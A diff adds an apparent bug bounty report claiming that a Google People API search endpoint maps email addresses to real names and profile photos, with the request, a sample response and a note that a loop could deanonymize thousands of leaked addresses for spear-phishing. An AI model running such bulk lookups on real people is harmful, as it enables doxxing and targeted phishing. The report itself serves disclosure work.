@@ -1,0 +1,49 @@
+Report Title: Mass User Deanonymization / Profile Mapping via public-facing Google Contacts API endpoint
+
+Target Product: Google Account Profile Services (people.googleapis.com / Google Contacts)
+Vulnerability Type: Information Disclosure / Privacy Bypass
+Severity: Medium
+
+Description:
+I have discovered a significant information disclosure vulnerability that allows an attacker to automatically deanonymize any Google user and map private email addresses directly to their real names and profile pictures.
+
+By querying an undocumented API endpoint used by Google Workspace sharing dialogues, an attacker can send bulk requests containing a list of target email addresses and receive the corresponding user's full name, registered profile nickname, and Google Avatar URL. This can be abused to perform large-scale OSINT mapping of anonymous email databases back to real-world identities.
+
+Step-by-Step Reconstruction:
+Make a POST request to the Google People/Sharing suggestion endpoint:
+
+POST /v1/people:searchContacts?alt=json HTTP/1.1
+Host: people.googleapis.com
+Authorization: Bearer [ANY_VALID_USER_OAUTH_TOKEN]
+Content-Type: application/json
+
+{
+  "query": "<REDACTED_PII>",
+  "readFields": "names,photos"
+}
+The server responds with a 200 OK status containing the private profile name and photo:
+
+{
+  "results": [
+    {
+      "person": {
+        "resourceName": "people/11029348102938102938",
+        "names": [
+          {
+            "displayName": "Johnathan Doe",
+            "familyName": "Doe",
+            "givenName": "Johnathan"
+          }
+        ],
+        "photos": [
+          {
+            "url": "https://lh3.googleusercontent.com/a-/ALV-user-avatar-hash=s100"
+          }
+        ]
+      }
+    }
+  ]
+}
+An attacker can write a simple Python loop script to automate this query for thousands of compromised emails, deanonymizing vast user lists.
+Impact:
+This allows attackers to easily associate pseudonymous email addresses with real identities, significantly improving the efficacy of targeted spear-phishing campaigns and compromising the privacy of users who use distinct email addresses to protect their anonymity.
